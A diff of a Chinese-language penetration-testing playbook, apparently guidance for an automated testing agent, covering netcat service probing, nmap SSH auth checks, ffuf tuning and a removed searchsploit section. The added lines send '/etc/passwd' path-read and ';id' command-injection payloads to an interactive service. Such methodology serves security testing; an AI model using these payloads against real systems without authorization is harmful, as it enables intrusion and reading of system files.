@@ -48,7 +48,11 @@ nc -vn -w 2 <TARGET_IP> <PORT> < /dev/null
 printf "HELP\n" | nc -w 3 <TARGET_IP> <PORT>
 printf "<ROLE_OR_TOKEN>\nHELP\n" | nc -w 3 <TARGET_IP> <PORT>
 
-# 3. 确认 SSH 真实支持的认证方法（区分仅公钥 vs keyboard-interactive/password 及旧主机密钥兼容）
+# 3. 交互菜单文件操作与命令注入探测（遇到文件读取/下载提示如 VIEW / FILE / DOWNLOAD 时，依次测绝对路径、相对穿越与命令分隔符）
+(printf "<ROLE_OR_TOKEN>\n"; sleep 0.3; printf "<FILE_CMD>\n"; sleep 0.3; printf "/etc/passwd\n"; sleep 0.5) | nc -w 3 <TARGET_IP> <PORT>
+(printf "<ROLE_OR_TOKEN>\n"; sleep 0.3; printf "<FILE_CMD>\n"; sleep 0.3; printf ";id\n"; sleep 0.5) | nc -w 3 <TARGET_IP> <PORT>
+
+# 4. 确认 SSH 真实支持的认证方法（区分仅公钥 vs keyboard-interactive/password 及旧主机密钥兼容）
 nmap -n -Pn -p <PORT> --script ssh-auth-methods --script-timeout 15s <TARGET_IP>
 # 若仅允许 keyboard-interactive 或提示 no matching host key，尝试：
 # ssh -p <PORT> -o PreferredAuthentications=keyboard-interactive -o HostKeyAlgorithms=+ssh-rsa <USER>@<TARGET_IP>
@@ -84,23 +88,3 @@ ffuf -noninteractive -u "http://<TARGET_HOST>:<PORT>/FUZZ" -H "Authorization: Ba
 - `ffuf` 默认并发高达 `-t 40`，打单线程静态服务（如 `SimpleHTTP`）会严重排队阻塞，**必须显式限 `-t 10`**；若单字典扫描预计超过 2 分钟，直接给 `bash` 传够 `timeoutMs` 一次跑完，不要人为用过小的 `-maxtime` 腰斩扫描再从头重跑；
 - **大词表与 `-e` 互斥**：使用 `/usr/share/seclists/Discovery/Web-Content/raft-small-words.txt`（~4.3 万词）时**严禁再叠加 `-e` 扩展名**（少量后缀也会放大至十万级请求）；确需 `-e` 试探少量扩展名时仅配 `common.txt` 级小字典；命中少即如实登记结项，严禁擅自改跑 8 万行大字典（`dirbuster`）；
 - **默认首页陷阱**：目录存在 `index.html` 时，`GET /` 只返回网页源码而不展示目录列表，**绝不能因为根路径没看到 `Directory listing` 就误判根目录没有其他兄弟子目录**。
-
----
-
-## Searchsploit 本地漏洞检索 (Searchsploit) <a id="searchsploit-offline"></a>
-`[ExpeL Confidence: 3 | Hits: 2]`
-
-### 适用场景
-- 已通过 Nmap 或 HTTP 响应头识别出明确的软件与版本号。
-
-### 探测与测试模式
-```bash
-# 本地离线检索已知 PoC
-searchsploit "Apache 2.4.49" --json | jq -r '.RESULTS_EXPLOIT[] | {Title: .Title, Path: .Path, EDB_ID: ."EDB-ID"}'
-```
-
-### 验证判据
-- 获取本地 PoC 脚本路径（如 `/usr/share/exploitdb/exploits/multiple/webapps/50383.sh`）。
-
-### 注意事项与限制
-- 采纳 ARTEX 铁律：检索出的 PoC 仅作参考，严禁未经验证直接当漏洞上报。
